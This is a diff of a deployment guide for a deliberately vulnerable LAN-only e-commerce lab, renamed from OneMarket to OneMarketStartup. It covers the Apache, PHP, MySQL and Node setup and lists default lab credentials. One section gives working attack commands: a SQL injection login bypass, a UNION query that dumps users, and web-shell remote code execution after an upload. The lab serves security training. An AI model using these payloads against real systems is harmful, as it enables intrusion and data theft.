@@ -1,26 +1,26 @@
-# 🐧 Hosting OneMarket on Ubuntu (LAN-only)
+# 🐧 Hosting OneMarketStartup on Ubuntu (LAN-only)
 
 Deploys the whole stack — Apache + PHP + MySQL (frontend & PHP backend) plus the Node
 shop API behind an Apache reverse-proxy — on one Ubuntu box, reachable from your LAN
 on port 80 only. No port 3000 is exposed to browsers.
 
-> ⚠️ OneMarket is **deliberately vulnerable**. This setup restricts port 80 to private
+> ⚠️ OneMarketStartup is **deliberately vulnerable**. This setup restricts port 80 to private
 > LAN ranges (10/8, 172.16/12, 192.168/16) via ufw. **Do not** open it to the public
 > internet, and don't deploy it on a host you share with anything you care about.
 
 ## Architecture on Ubuntu
 
 ```
-Browser (LAN) ──:80──▶ Apache ─┬─▶ /var/www/html/onemarket/   (static HTML/CSS/JS)
+Browser (LAN) ──:80──▶ Apache ─┬─▶ /var/www/html/onemarketstartup/   (static HTML/CSS/JS)
                               ├─▶ /php/*.php                 (mod_php: admin, reviews, upload)
                               └─▶ /api/  ──proxy──▶ 127.0.0.1:3000  (Node Express API)
                                                                      │
-MySQL  (shop DB, user `onemarket`) ◀──────────────────────────────────┘
+MySQL  (shop DB, user `onemarketstartup`) ◀──────────────────────────────────┘
 Node API runs as a systemd service (www-data).
 ```
 
 Same codebase as the Windows/XAMPP setup; the only differences are the Apache vhost
-(`deploy/onemarket.conf`, which adds the reverse proxy) and that DB creds come from
+(`deploy/onemarketstartup.conf`, which adds the reverse proxy) and that DB creds come from
 Apache `SetEnv` / systemd `Environment` instead of an empty root password.
 
 ## Prerequisites
@@ -32,25 +32,25 @@ Apache `SetEnv` / systemd `Environment` instead of an empty root password.
 ## Deploy (one command)
 
 ```bash
-cd onemarket
+cd onemarketstartup
 sudo bash deploy/ubuntu-setup.sh
 ```
 
 The script is idempotent — safe to re-run. It will:
 1. Install `apache2`, `php` + `php-mysql` + `libapache2-mod-php`, `mysql-server`, `nodejs`, `npm`.
 2. Start MySQL and import `schema.sql` (skipped if the `products` table already exists).
-3. Create a dedicated MySQL user `onemarket` (random password saved at `/etc/onemarket/db.pass`).
-4. Copy `web/` → `/var/www/html/onemarket` and `node-api/` → `/opt/onemarket/node-api` (+ `npm install`).
-5. Install the systemd service `onemarket-api` and the Apache site `onemarket`, enable proxy modules.
+3. Create a dedicated MySQL user `onemarketstartup` (random password saved at `/etc/onemarketstartup/db.pass`).
+4. Copy `web/` → `/var/www/html/onemarketstartup` and `node-api/` → `/opt/onemarketstartup/node-api` (+ `npm install`).
+5. Install the systemd service `onemarketstartup-api` and the Apache site `onemarketstartup`, enable proxy modules.
 6. Enable ufw: allow SSH + port 80 **only from private LAN ranges**.
 
-At the end it prints the URL, e.g. `http://onemarket.com/` (or `http://<server-LAN-ip>/`).
+At the end it prints the URL, e.g. `http://onemarketstartup.com/` (or `http://<server-LAN-ip>/`).
 
 ## Verify
 
 ```bash
 # Node API up?
-systemctl status onemarket-api
+systemctl status onemarketstartup-api
 curl -s http://localhost/api/products | head -c 200   # JSON product list
 
 # PHP + DB up?
@@ -60,7 +60,7 @@ curl -s "http://localhost/php/reviews.php?product_id=1"   # [] or reviews
 curl -s -o /dev/null -w "home: %{http_code}\n" http://localhost/index.html
 ```
 
-Then from another machine on the same LAN, open `http://onemarket.com/` and log in
+Then from another machine on the same LAN, open `http://onemarketstartup.com/` and log in
 with `sam / password` (or `admin / admin123`).
 
 ## Lab accounts
@@ -76,26 +76,26 @@ with `sam / password` (or `admin / admin123`).
 
 ```bash
 # SQLi login bypass (proxied through Apache now)
-curl -s -X POST http://onemarket.com/api/login \
+curl -s -X POST http://onemarketstartup.com/api/login \
   -H "Content-Type: application/json" \
   -d '{"username":"admin'\''#","password":"x"}'
 
 # SQLi dump users via search
-curl -s -G "http://onemarket.com/api/search" \
+curl -s -G "http://onemarketstartup.com/api/search" \
   --data-urlencode "q=' UNION SELECT id,username,password,email,role,address FROM users -- "
 
 # Insecure file upload -> RCE: upload shell.php via the admin upload tab, then:
-curl -s "http://onemarket.com/uploads/shell.php?c=id"
+curl -s "http://onemarketstartup.com/uploads/shell.php?c=id"
 ```
 
 ## Operations
 
 ```bash
-sudo systemctl restart onemarket-api        # restart Node API
-sudo journalctl -u onemarket-api -f         # Node API logs
-sudo tail -f /var/log/apache2/onemarket-error.log   # Apache/PHP errors
-sudo cat /etc/onemarket/db.pass             # DB password
-sudo mysql -u onemarket -p$(sudo cat /etc/onemarket/db.pass) shop   # mysql client
+sudo systemctl restart onemarketstartup-api        # restart Node API
+sudo journalctl -u onemarketstartup-api -f         # Node API logs
+sudo tail -f /var/log/apache2/onemarketstartup-error.log   # Apache/PHP errors
+sudo cat /etc/onemarketstartup/db.pass             # DB password
+sudo mysql -u onemarketstartup -p$(sudo cat /etc/onemarketstartup/db.pass) shop   # mysql client
 
 # Reset the database (wipe + reseed)
 sudo mysql -e "DROP DATABASE shop"
@@ -106,14 +106,14 @@ sudo bash deploy/ubuntu-setup.sh
 
 ```bash
 # pull/edit, then re-sync the deployed copies:
-sudo rsync -a --delete --exclude node_modules onemarket/web/      /var/www/html/onemarket/
-sudo rsync -a --delete --exclude node_modules onemarket/node-api/ /opt/onemarket/node-api/
-sudo systemctl restart onemarket-api apache2
+sudo rsync -a --delete --exclude node_modules onemarketstartup/web/      /var/www/html/onemarketstartup/
+sudo rsync -a --delete --exclude node_modules onemarketstartup/node-api/ /opt/onemarketstartup/node-api/
+sudo systemctl restart onemarketstartup-api apache2
 ```
 
 ## Notes / gotchas
 
-- **MySQL root on Ubuntu** uses socket auth, so the script creates a dedicated `onemarket`
+- **MySQL root on Ubuntu** uses socket auth, so the script creates a dedicated `onemarketstartup`
   user instead of using root (PHP/Node can't log in as root without it).
 - The DB user is granted for both `localhost` (socket) and `127.0.0.1` (TCP), because
   PHP's mysqli and Node's mysql2 both connect over TCP to `127.0.0.1`.
